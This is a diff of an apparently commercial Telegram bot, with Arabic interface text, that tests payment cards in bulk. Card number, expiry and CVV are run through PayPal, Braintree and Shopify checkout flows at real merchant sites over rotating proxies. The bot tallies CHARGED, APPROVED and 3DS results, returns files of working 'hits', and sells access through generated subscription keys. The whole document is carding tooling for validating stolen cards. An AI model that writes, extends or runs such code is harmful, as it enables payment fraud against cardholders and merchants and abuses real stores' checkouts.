-                    "elapsed": SINGLE_TIMEOUT, "proxy": "-",
-                    "site": "scienceforthechurch.org"}
         except Exception as e:
             return {"status": "ERROR", "message": f"{type(e).__name__}",
-                    "card": mask(c["cc"]), "elapsed": 0,
-                    "proxy": "-", "site": "scienceforthechurch.org"}
+                    "card": mask(c["cc"]), "elapsed": 0, "proxy": "-"}
 
     tasks = [asyncio.create_task(one(c)) for c in cards]
     try:
@@ -1082,18 +904,11 @@ async def run_bulk_paypal(update, u, raw):
                 eta = int((total - done) / speed) if speed > 0 else 0
 
                 board = (
-                    f"💰 <b>PayPal $1</b> — {done}/{total}\n"
-                    f"━━━━━━━━━━━━━━━━━━━━\n"
+                    f"💰 <b>PayPal</b> — {done}/{total}\n"
                     f"{progress_bar(done, total)} {pct}%\n"
-                    f"━━━━━━━━━━━━━━━━━━━━\n"
-                    f"✅ CHARGED   · {c.get('CHARGED', 0)}\n"
-                    f"⚡ APPROVED  · {c.get('APPROVED', 0) + c.get('LIVE', 0)}\n"
-                    f"🔐 3DS       · {c.get('3DS', 0)}\n"
-                    f"❌ DECLINED  · {c.get('DECLINED', 0)}\n"
-                    f"🛠 ERROR     · {c.get('ERROR', 0)}\n"
-                    f"━━━━━━━━━━━━━━━━━━━━\n"
-                    f"⚡ {speed:.1f}/s · ⏱ متبقي ~{eta}s\n"
-                    f"🕐 {int(elapsed)}s / {total} بطاقة"
+                    f"✅ {c.get('CHARGED', 0)} · ⚡ {c.get('APPROVED', 0) + c.get('LIVE', 0)}\n"
+                    f"🔐 {c.get('3DS', 0)} · ❌ {c.get('DECLINED', 0)} · 🛠 {c.get('ERROR', 0)}\n"
+                    f"⚡ {speed:.1f}/s · ⏱ ~{eta}s"
                 )
                 try:
                     await msg.edit_text(board, parse_mode=ParseMode.HTML)
@@ -1109,20 +924,12 @@ async def run_bulk_paypal(update, u, raw):
 
     hits = [r for r in res if r["status"] in ("CHARGED", "APPROVED", "LIVE", "3DS")]
     c = {}
-    err_reasons = {}
     for x in res:
         c[x["status"]] = c.get(x["status"], 0) + 1
-        if x["status"] == "ERROR":
-            reason = (x.get("message") or "?")[:40]
-            err_reasons[reason] = err_reasons.get(reason, 0) + 1
     summary = f"<b>💰 PayPal — خلاصة</b> — {total}\n" + " · ".join(
         f"{ICONS.get(k, '❔')} {k}: <b>{v}</b>" for k, v in sorted(c.items()))
     if bad:
         summary += f"\nسطور خربانة: {bad}"
-    if err_reasons:
-        summary += "\n\n❌ <b>أسباب الفشل:</b>\n"
-        for reason, cnt in sorted(err_reasons.items(), key=lambda x: -x[1])[:5]:
-            summary += f"  • {html.escape(reason)}: <b>{cnt}</b>\n"
     await msg.edit_text(summary, parse_mode=ParseMode.HTML,
                         reply_markup=kb_main(tg))
 
@@ -1130,8 +937,7 @@ async def run_bulk_paypal(update, u, raw):
     if hits:
         body = "\n".join(
             f"{r['card']}|{r['status']}|{r.get('message') or '-'}"
-            for r in hits
-        )
+            for r in hits)
         await update.message.reply_document(
             document=io.BytesIO(body.encode()),
             filename=f"paypal_hits_{stamp}.txt",
@@ -1148,67 +954,24 @@ async def run_single_paypal_direct(update, u, card):
         if not p:
             return await update.message.reply_text("❌ صيغة البطاقة غير صالحة.")
 
-        rows = DB.proxies_of(u["tg_id"])
-        if not rows:
-            return await no_proxy_msg(update)
+        bin_info = await bin_lookup.lookup(p["cc"][:6])
+        user_name = get_user_name(u)
 
         m = await update.message.reply_text(
-            f"💎 <b>PayPal Direct</b>\n"
-            f"💳 <code>{html.escape(mask(card))}</code>\n"
-            f"⏱ جاري الفحص...",
+            f"💎 فحص PayPal Direct {html.escape(mask(card))}...",
             parse_mode=ParseMode.HTML)
 
-        async def progress_updater():
-            secs = 0
-            while True:
-                await asyncio.sleep(10)
-                secs += 10
-                try:
-                    await m.edit_text(
-                        f"💎 <b>PayPal Direct</b>\n"
-                        f"💳 <code>{html.escape(mask(card))}</code>\n"
-                        f"⏱ {secs}s...",
-                        parse_mode=ParseMode.HTML)
-                except Exception:
-                    pass
+        async def check_fn(proxy=None):
+            return await PAYPAL_DIRECT.check(p["cc"], p["mm"], p["yy"], p["cvv"],
+                                              proxy=proxy, log=log.info)
 
-        prog_task = asyncio.create_task(progress_updater())
-        try:
-            tries = min(PROXY_TRIES, len(rows))
-            r = None
-            for i in range(tries):
-                px = PX.POOL.next(u["tg_id"], rows)
-                if not px:
-                    continue
-                try:
-                    r = await asyncio.wait_for(
-                        PAYPAL_DIRECT.check(p["cc"], p["mm"], p["yy"], p["cvv"],
-                                            proxy=px["url"], log=log.info),
-                        timeout=SINGLE_TIMEOUT)
-                except asyncio.TimeoutError:
-                    r = {"status": "ERROR", "message": "مهلة",
-                         "card": mask(card), "elapsed": SINGLE_TIMEOUT,
-                         "proxy": px["url"], "site": "switchupcb.com"}
-                except Exception as e:
-                    r = {"status": "ERROR", "message": f"{type(e).__name__}",
-                         "card": mask(card), "elapsed": 0,
-                         "proxy": px["url"], "site": "switchupcb.com"}
-                DB.report_proxy(px["id"], not is_proxy_error(r))
-                if not is_proxy_error(r):
-                    break
-        finally:
-            prog_task.cancel()
-            try:
-                await prog_task
-            except asyncio.CancelledError:
-                pass
-
-        if is_proxy_error(r):
-            return await proxy_dead_msg(update)
-
+        r, proxy_ok = await run_check_with_fallback(check_fn, u, card)
         DB.add_usage(u["tg_id"], 1)
-        await m.edit_text(rtext(r) + "\n\n" + quota_line(DB.get_user(u['tg_id'])),
-                          parse_mode=ParseMode.HTML,
+
+        txt = format_card_result(card, r, bin_info, user_name, proxy_ok, "PayPal Direct")
+        txt += f"\n\n{quota_line(DB.get_user(u['tg_id']))}"
+
+        await m.edit_text(txt, parse_mode=ParseMode.HTML,
                           reply_markup=kb_main(u["tg_id"]),
                           disable_web_page_preview=True)
         await push_hit(update.get_bot(), u["tg_id"], r)
@@ -1231,10 +994,6 @@ async def run_bulk_paypal_direct(update, u, raw):
     if not cards:
         return await update.message.reply_text("❌ لا بطاقات صالحة.")
 
-    rows = DB.proxies_of(u["tg_id"])
-    if not rows:
-        return await no_proxy_msg(update)
-
     allowed = await gate(update, u, len(cards))
     if not allowed:
         return
@@ -1253,32 +1012,22 @@ async def run_bulk_paypal_direct(update, u, raw):
 
     msg = await update.message.reply_text(
         f"💎 <b>PayPal Direct — {total} بطاقة</b>\n"
-        f"━━━━━━━━━━━━━━━━━━━━\n"
+        f"{progress_bar(0, total)} 0%\n"
         f"⏱ بانتظار أول نتيجة...{note}",
         parse_mode=ParseMode.HTML)
 
     res, done, last, t0 = [], 0, 0.0, time.time()
 
     async def one(c):
+        async def check_fn(proxy=None):
+            return await PAYPAL_DIRECT.check(c["cc"], c["mm"], c["yy"], c["cvv"],
+                                              proxy=proxy, log=log.info)
         try:
-            px = PX.POOL.next(tg, rows)
-            if not px:
-                return {"status": "ERROR", "message": "لا بروكسي", "card": mask(c["cc"]),
-                        "elapsed": 0, "proxy": "-", "site": "switchupcb.com"}
-            r = await asyncio.wait_for(
-                PAYPAL_DIRECT.check(c["cc"], c["mm"], c["yy"], c["cvv"],
-                                    proxy=px["url"], log=log.info),
-                timeout=SINGLE_TIMEOUT)
-            DB.report_proxy(px["id"], not is_proxy_error(r))
+            r, _ = await run_check_with_fallback(check_fn, u, f"{c['cc']}|{c['mm']}|{c['yy']}|{c['cvv']}")
             return r
-        except asyncio.TimeoutError:
-            return {"status": "ERROR", "message": "مهلة", "card": mask(c["cc"]),
-                    "elapsed": SINGLE_TIMEOUT, "proxy": "-",
-                    "site": "switchupcb.com"}
         except Exception as e:
             return {"status": "ERROR", "message": f"{type(e).__name__}",
-                    "card": mask(c["cc"]), "elapsed": 0,
-                    "proxy": "-", "site": "switchupcb.com"}
+                    "card": mask(c["cc"]), "elapsed": 0, "proxy": "-"}
 
     tasks = [asyncio.create_task(one(c)) for c in cards]
     try:
@@ -1304,17 +1053,10 @@ async def run_bulk_paypal_direct(update, u, raw):
 
                 board = (
                     f"💎 <b>PayPal Direct</b> — {done}/{total}\n"
-                    f"━━━━━━━━━━━━━━━━━━━━\n"
                     f"{progress_bar(done, total)} {pct}%\n"
-                    f"━━━━━━━━━━━━━━━━━━━━\n"
-                    f"✅ CHARGED   · {c.get('CHARGED', 0)}\n"
-                    f"⚡ APPROVED  · {c.get('APPROVED', 0) + c.get('LIVE', 0)}\n"
-                    f"🔐 3DS       · {c.get('3DS', 0)}\n"
-                    f"❌ DECLINED  · {c.get('DECLINED', 0)}\n"
-                    f"🛠 ERROR     · {c.get('ERROR', 0)}\n"
-                    f"━━━━━━━━━━━━━━━━━━━━\n"
-                    f"⚡ {speed:.1f}/s · ⏱ متبقي ~{eta}s\n"
-                    f"🕐 {int(elapsed)}s / {total} بطاقة"
+                    f"✅ {c.get('CHARGED', 0)} · ⚡ {c.get('APPROVED', 0) + c.get('LIVE', 0)}\n"
+                    f"🔐 {c.get('3DS', 0)} · ❌ {c.get('DECLINED', 0)} · 🛠 {c.get('ERROR', 0)}\n"
+                    f"⚡ {speed:.1f}/s · ⏱ ~{eta}s"
                 )
                 try:
                     await msg.edit_text(board, parse_mode=ParseMode.HTML)
@@ -1330,20 +1072,12 @@ async def run_bulk_paypal_direct(update, u, raw):
 
     hits = [r for r in res if r["status"] in ("CHARGED", "APPROVED", "LIVE", "3DS")]
     c = {}
-    err_reasons = {}
     for x in res:
         c[x["status"]] = c.get(x["status"], 0) + 1
-        if x["status"] == "ERROR":
-            reason = (x.get("message") or "?")[:40]
-            err_reasons[reason] = err_reasons.get(reason, 0) + 1
     summary = f"<b>💎 PayPal Direct — خلاصة</b> — {total}\n" + " · ".join(
         f"{ICONS.get(k, '❔')} {k}: <b>{v}</b>" for k, v in sorted(c.items()))
     if bad:
         summary += f"\nسطور خربانة: {bad}"
-    if err_reasons:
-        summary += "\n\n❌ <b>أسباب الفشل:</b>\n"
-        for reason, cnt in sorted(err_reasons.items(), key=lambda x: -x[1])[:5]:
-            summary += f"  • {html.escape(reason)}: <b>{cnt}</b>\n"
     await msg.edit_text(summary, parse_mode=ParseMode.HTML,
                         reply_markup=kb_main(tg))
 
@@ -1351,8 +1085,7 @@ async def run_bulk_paypal_direct(update, u, raw):
     if hits:
         body = "\n".join(
             f"{r['card']}|{r['status']}|{r.get('message') or '-'}"
-            for r in hits
-        )
+            for r in hits)
         await update.message.reply_document(
             document=io.BytesIO(body.encode()),
             filename=f"paypal_direct_hits_{stamp}.txt",
@@ -1366,9 +1099,8 @@ async def chk_cmd(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
     if len(a) >= 2:
         return await run_single_shopify(update, u, a[0], a[1], "charge")
     return await update.message.reply_text(
-        "📖 <b>الاستخدام:</b>\n<code>/chk site.com 4242...</code>",
-        parse_mode=ParseMode.HTML,
-        reply_markup=kb_main(u["tg_id"]))
+        "📖 <code>/chk site.com 4242...</code>",
+        parse_mode=ParseMode.HTML, reply_markup=kb_main(u["tg_id"]))
 
 
 async def mchk_cmd(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
@@ -1380,18 +1112,16 @@ async def mchk_cmd(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
             f"📄 أرسل ملف .txt\n🌐 {html.escape(a[0])}",
             parse_mode=ParseMode.HTML, reply_markup=kb_cancel())
     STATE[u["tg_id"]] = {"step": "shopify_site"}
-    return await update.message.reply_text("🔗 أرسل رابط المتجر:",
-                                           reply_markup=kb_cancel())
+    return await update.message.reply_text("🔗 أرسل رابط المتجر:", reply_markup=kb_cancel())
 
 
 async def st_cmd(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
     u = DB.sync_user(update.effective_user)
-    a = ctx.args
-    if len(a) >= 1:
-        return await run_single_braintree(update, u, a[0])
+    if ctx.args:
+        return await run_single_braintree(update, u, ctx.args[0])
     STATE[u["tg_id"]] = {"step": "braintree_card"}
     return await update.message.reply_text(
-        "💳 أرسل البطاقة\nمثال: <code>5143...|04|30|340</code>",
+        "💳 أرسل البطاقة\n<code>5143...|04|30|340</code>",
         parse_mode=ParseMode.HTML, reply_markup=kb_cancel())
 
 
@@ -1403,12 +1133,11 @@ async def mst_cmd(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
 
 async def pp_cmd(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
     u = DB.sync_user(update.effective_user)
-    a = ctx.args
-    if len(a) >= 1:
-        return await run_single_paypal(update, u, a[0])
+    if ctx.args:
+        return await run_single_paypal(update, u, ctx.args[0])
     STATE[u["tg_id"]] = {"step": "paypal_card"}
     return await update.message.reply_text(
-        "💰 أرسل البطاقة\nمثال: <code>5143...|04|30|340</code>",
+        "💰 أرسل البطاقة\n<code>5143...|04|30|340</code>",
         parse_mode=ParseMode.HTML, reply_markup=kb_cancel())
 
 
@@ -1420,12 +1149,11 @@ async def mpp_cmd(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
 
 async def ppd_cmd(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
     u = DB.sync_user(update.effective_user)
-    a = ctx.args
-    if len(a) >= 1:
-        return await run_single_paypal_direct(update, u, a[0])
+    if ctx.args:
+        return await run_single_paypal_direct(update, u, ctx.args[0])
     STATE[u["tg_id"]] = {"step": "paypal_direct_card"}
     return await update.message.reply_text(
-        "💎 أرسل البطاقة\nمثال: <code>5143...|04|30|340</code>",
+        "💎 أرسل البطاقة\n<code>5143...|04|30|340</code>",
         parse_mode=ParseMode.HTML, reply_markup=kb_cancel())
 
 
@@ -1445,22 +1173,15 @@ async def dot_handler(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
     rest = parts[1] if len(parts) > 1 else ""
     ctx.args = rest.split() if rest else []
 
-    if cmd == "chk":
-        return await chk_cmd(update, ctx)
-    if cmd == "mchk":
-        return await mchk_cmd(update, ctx)
-    if cmd == "st":
-        return await st_cmd(update, ctx)
-    if cmd == "mst":
-        return await mst_cmd(update, ctx)
-    if cmd == "pp":
-        return await pp_cmd(update, ctx)
-    if cmd == "mpp":
-        return await mpp_cmd(update, ctx)
-    if cmd == "ppd":
-        return await ppd_cmd(update, ctx)
-    if cmd == "mppd":
-        return await mppd_cmd(update, ctx)
+    handlers = {
+        "chk": chk_cmd, "mchk": mchk_cmd,
+        "st": st_cmd, "mst": mst_cmd,
+        "pp": pp_cmd, "mpp": mpp_cmd,
+        "ppd": ppd_cmd, "mppd": mppd_cmd,
+    }
+    fn = handlers.get(cmd)
+    if fn:
+        return await fn(update, ctx)
 
 
 # ---------------- router ----------------
@@ -1560,11 +1281,11 @@ async def on_text(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
     if not st:
         return await update.message.reply_text(
             "📖 استخدم الأوامر:\n"
-            "• <code>/chk site.com card</code> — Shopify\n"
-            "• <code>/st card</code> — Braintree\n"
-            "• <code>/pp card</code> — PayPal\n"
-            "• <code>/ppd card</code> — PayPal Direct\n"
-            "• <code>/me</code> — حسابي",
+            "• <code>/chk site.com card</code>\n"
+            "• <code>/st card</code>\n"
+            "• <code>/pp card</code>\n"
+            "• <code>/ppd card</code>\n"
+            "• <code>/me</code>",
             parse_mode=ParseMode.HTML, reply_markup=kb_main(tg))
 
 
@@ -1613,17 +1334,42 @@ async def genkey(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
     a = ctx.args
     if not a or a[0] not in DB.DURATIONS:
         return await update.message.reply_text(
-            "مثال: <code>/genkey 30d 5</code>\nالمدد: <code>"
-            + " ".join(DB.DURATIONS) + "</code>", parse_mode=ParseMode.HTML)
+            "مثال: <code>/genkey 30d 5</code>\n"
+            "أو <code>/genkey 30d 5 10 3</code>\n"
+            "  (<code>slots</code> <code>devices</code>)\n\n"
+            "المدد: <code>" + " ".join(DB.DURATIONS) + "</code>",
+            parse_mode=ParseMode.HTML)
+
+    label = a[0]
     count = min(int(a[1]), 50) if len(a) > 1 and a[1].isdigit() else 1
-    dev = int(a[2]) if len(a) > 2 and a[2].isdigit() else None
-    codes = DB.new_keys(a[0], count, update.effective_user.id, dev)
+    slots = int(a[2]) if len(a) > 2 and a[2].isdigit() else 1
+    devices = int(a[3]) if len(a) > 3 and a[3].isdigit() else 1
+
+    codes = DB.new_keys(label, count, update.effective_user.id, devices, slots)
     if not codes:
         return await update.message.reply_text("❌ فشل إنشاء المفاتيح.")
-    await update.message.reply_text(
-        f"✅ <b>{len(codes)}</b> مفتاح · {a[0]}\n\n"
-        + "\n".join(f"<code>{c}</code>" for c in codes),
-        parse_mode=ParseMode.HTML)
+
+    days = DB.DURATIONS.get(label, 0)
+    days_text = "مدى الحياة" if days >= 36500 else f"{days} يوم"
+
+    for code in codes:
+        msg = (
+            f"⚡ <b>𝙆𝙚𝙮 𝙂𝙚𝙣𝙚𝙧𝙖𝙩𝙚𝙙</b> ⚡\n"
+            f"━━━━━━━━━━━━━━━━━━━━\n\n"
+            f"┣ ⚡ <b>𝗞𝗲𝘆</b> ➜ <code>{code}</code>\n"
+            f"┣ ⚡ <b>𝗦𝗹𝗼𝘁𝘀</b> ➜ <b>{slots}</b> users can redeem\n"
+            f"┣ ⚡ <b>𝗗𝗲𝘃𝗶𝗰𝗲𝘀</b> ➜ <b>{devices}</b> per user\n"
+            f"┣ ⚡ <b>𝗣𝗹𝗮𝗻</b> ➜ <b>{days_text}</b>\n\n"
+            f"⚡ <b>Users redeem with</b>\n"
+            f"<code>/redeem {code}</code>"
+        )
+        await update.message.reply_text(msg, parse_mode=ParseMode.HTML)
+
+    if count > 1:
+        await update.message.reply_text(
+            f"✅ <b>تم إنشاء {count} مفتاح</b>\n"
+            f"📦 {label} · {slots} users · {devices} devices",
+            parse_mode=ParseMode.HTML)
 
 
 async def keys_cmd(update: Update, _):
@@ -1635,8 +1381,13 @@ async def keys_cmd(update: Update, _):
     out = []
     for r in rows:
         st = "🚫" if r["revoked"] else ("⌛️" if (r["expires_at"] or 0) < time.time() else "✅")
-        out.append(f"{st} <code>{r['code']}</code> "
-                   f"{len(DB.devices_of(r['code']))}/{r['max_devices']}")
+        slots = r.get("slots") or 1
+        devices = r.get("max_devices") or 1
+        used = len(DB.devices_of(r["code"]))
+        out.append(
+            f"{st} <code>{r['code']}</code>\n"
+            f"   📦 {r['label']} · {used}/{slots} users · {devices} devices"
+        )
     await update.message.reply_text("\n".join(out), parse_mode=ParseMode.HTML)
 
 
@@ -1756,8 +1507,7 @@ async def stores_start(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
         return await update.message.reply_text("⚠️ store_finder يعمل بالفعل.")
     STORE_FINDER_TASK = asyncio.create_task(_store_finder_task(ctx.application))
     await update.message.reply_text(
-        "✅ بدأ باحث المتاجر.\nسترسل المتاجر الصالحة لك هنا تلقائياً.\n"
-        "للإيقاف: /stores_stop")
+        "✅ بدأ باحث المتاجر.\nللإيقاف: /stores_stop")
 
 
 async def stores_stop(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
